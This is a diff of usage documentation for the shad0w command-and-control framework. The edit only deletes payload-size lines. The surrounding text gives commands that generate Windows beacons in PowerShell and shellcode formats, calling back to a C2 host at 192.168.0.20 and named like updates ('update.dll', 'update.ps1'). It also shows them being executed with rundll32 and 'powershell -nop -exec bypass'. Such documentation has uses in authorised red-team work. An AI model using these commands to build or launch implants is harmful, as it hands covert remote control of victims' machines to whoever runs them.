@@ -143,8 +143,7 @@ C:\Users\lee\Downloads>rundll32 update.dll,x
 You will see a pop-up error message. If you click on OK, you will lose your beacon.  
 This execution method is just for testing the payload and is not for use in the real world. 
 
-* Generate a secure static beacon in PowerShell format.  
-Size: 3263906 bytes
+* Generate a secure static beacon in PowerShell format.
 
 ```
 shad0w beacon -p x64/windows/secure/static -H 192.168.0.20 -f psh -o update.ps1
@@ -157,15 +156,13 @@ C:\Users\lee\Downloads>powershell -nop -exec bypass
 PS C:\Users\lee\Downloads>.\update.ps1
 ```
 
-* Generate a secure static beacon in shellcode format.  
-Size: 661664 bytes
+* Generate a secure static beacon in shellcode format.
 
 ```
 shad0w beacon -p x64/windows/secure/static -H 192.168.0.20 -f raw -o update.bin
 ```
 
-* Generate a secure staged beacon in shellcode format.  
-Size: 336080 bytes
+* Generate a secure staged beacon in shellcode format.
 
 ```
 shad0w beacon -p x64/windows/secure -H 192.168.0.20 -f raw -o update-staged.bin
